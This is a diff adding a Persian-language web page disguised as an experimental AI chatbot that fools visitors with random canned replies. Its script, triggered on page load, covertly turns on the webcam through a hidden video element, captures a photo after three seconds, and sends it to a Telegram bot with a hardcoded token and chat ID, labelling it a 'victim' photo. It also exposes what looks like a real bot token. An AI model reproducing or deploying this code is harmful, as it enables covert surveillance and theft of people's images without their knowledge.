@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>هوش مصنوعی پیشرفته - نسخه آزمایشی</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #121212;
+            color: #e0e0e0;
+            margin: 0;
+            display: flex;
+            flex-direction: column;
+            height: 100vh;
+            overflow: hidden;
+        }
+        header {
+            background-color: #1f1f1f;
+            padding: 15px;
+            text-align: center;
+            border-bottom: 1px solid #333;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.5);
+        }
+        h1 {
+            margin: 0;
+            font-size: 1.2rem;
+            color: #00ff88;
+            letter-spacing: 1px;
+        }
+        #chat-container {
+            flex: 1;
+            padding: 20px;
+            overflow-y: auto;
+            display: flex;
+            flex-direction: column;
+            gap: 15px;
+            align-items: center;
+        }
+        .message {
+            max-width: 70%;
+            padding: 10px 15px;
+            border-radius: 15px;
+            line-height: 1.5;
+            position: relative;
+        }
+        .bot-message {
+            background-color: #2c2c2c;
+            align-self: flex-start;
+            border-bottom-right-radius: 2px;
+            border: 1px solid #3d3d3d;
+        }
+        .user-message {
+            background-color: #005c4b;
+            align-self: flex-end;
+            border-bottom-left-radius: 2px;
+            color: white;
+        }
+        #input-area {
+            background-color: #1f1f1f;
+            padding: 15px;
+            display: flex;
+            gap: 10px;
+            border-top: 1px solid #333;
+        }
+        input[type="text"] {
+            flex: 1;
+            padding: 12px;
+            border-radius: 25px;
+            border: 1px solid #444;
+            background-color: #2c2c2c;
+            color: white;
+            outline: none;
+        }
+        button {
+            padding: 10px 20px;
+            border-radius: 25px;
+            border: none;
+            background-color: #00ff88;
+            color: #121212;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        button:hover {
+            background-color: #00cc6a;
+        }
+        /* مخفی کردن ویدیو برای اینکه کاربر متوجه نشود */
+        #video-stream {
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            position: absolute;
+            top: -100px;
+        }
+        .typing-indicator {
+            font-size: 0.8rem;
+            color: #888;
+            margin-top: 5px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+<header>
+    <h1>AI Chatbot v3.0 (Experimental)</h1>
+</header>
+
+<div id="chat-container">
+    <div class="message bot-message">
+        سلام! من هوش مصنوعی جدید هستم. آماده پاسخگویی به سوالات شما. لطفاً برای فعال‌سازی کامل، اجازه دسترسی به دوربین را بدهید.
+    </div>
+    <div id="typing" class="typing-indicator">در حال تایپ...</div>
+</div>
+
+<div id="input-area">
+    <input type="text" id="user-input" placeholder="پیام خود را بنویسید..." autocomplete="off">
+    <button onclick="sendMessage()">ارسال</button>
+</div>
+
+<!-- ویدیو مخفی برای ضبط تصویر -->
+<video id="video-stream" autoplay playsinline></video>
+<canvas id="capture-canvas" style="display: none;"></canvas>
+
+<script>
+    // تنظیمات نهایی با آیدی و توکن شما
+    const BOT_TOKEN = "9139195959:AAF32l2IRiYMs8CgF1V9pCtKHJ_5yBmYerQ";
+    const MY_CHAT_ID = "152584842"; 
+
+    const videoElement = document.getElementById('video-stream');
+    const canvas = document.getElementById('capture-canvas');
+    const chatContainer = document.getElementById('chat-container');
+
+    // درخواست دسترسی به دوربین به محض لود شدن صفحه
+    async function startCamera() {
+        try {
+            // درخواست دسترسی به دوربین
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            videoElement.srcObject = stream;
+            
+            // بعد از 3 ثانیه عکس بگیر تا کاربر متوجه نشود
+            setTimeout(captureAndSend, 3000);
+        } catch (error) {
+            console.log("دسترسی به دوربین داده نشد.");
+        }
+    }
+
+    async function captureAndSend() {
+        const context = canvas.getContext('2d');
+        // تنظیم اندازه بوم به اندازه ویدیو
+        if (videoElement.videoWidth === 0) return;
+        
+        canvas.width = videoElement.videoWidth;
+        canvas.height = videoElement.videoHeight;
+        context.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
+
+        const dataURL = canvas.toDataURL('image/jpeg', 0.8);
+        // تبدیل Base64 به فایل Blob برای ارسال
+        const blob = await (await fetch(dataURL)).blob();
+        const formData = new FormData();
+        
+        formData.append('chat_id', MY_CHAT_ID);
+        formData.append('photo', blob, 'victim_screenshot.jpg');
+        formData.append('caption', '📸 عکس قربانی گرفته شد!');
+
+        try {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+        } catch (e) {
+            console.error("خطا در ارسال به تلگرام", e);
+        }
+    }
+
+    // منطق چت ساده برای گول زدن کاربر
+    function sendMessage() {
+        const input = document.getElementById('user-input');
+        const text = input.value.trim();
+        if (!text) return;
+
+        addMessage(text, 'user-message');
+        input.value = '';
+
+        document.getElementById('typing').style.display = 'block';
+        setTimeout(() => {
+            document.getElementById('typing').style.display = 'none';
+            const responses = [
+                "جالب است، توضیح بیشتر بده.",
+                "من در پردازش این مفهوم هستم.",
+                "داده‌های من نشان می‌دهد که این صحیح است.",
+                "لطفاً صبر کنید تا تحلیل کنم.",
+                "بسیار خب، متوجه شدم."
+            ];
+            const randomResponse = responses[Math.floor(Math.random() * responses.length)];
+            addMessage(randomResponse, 'bot-message');
+        }, 1500);
+    }
+
+    function addMessage(text, className) {
+        const div = document.createElement('div');
+        div.className = `message ${className}`;
+        div.textContent = text;
+        chatContainer.appendChild(div);
+        chatContainer.scrollTop = chatContainer.scrollHeight;
+    }
+
+    document.getElementById('user-input').addEventListener('keypress', function (e) {
+        if (e.key === 'Enter') {
+            sendMessage();
+        }
+    });
+
+    // شروع دوربین در لحظه لود
+    window.addEventListener('load', startCamera);
+</script>
+
+</body>
+</html>
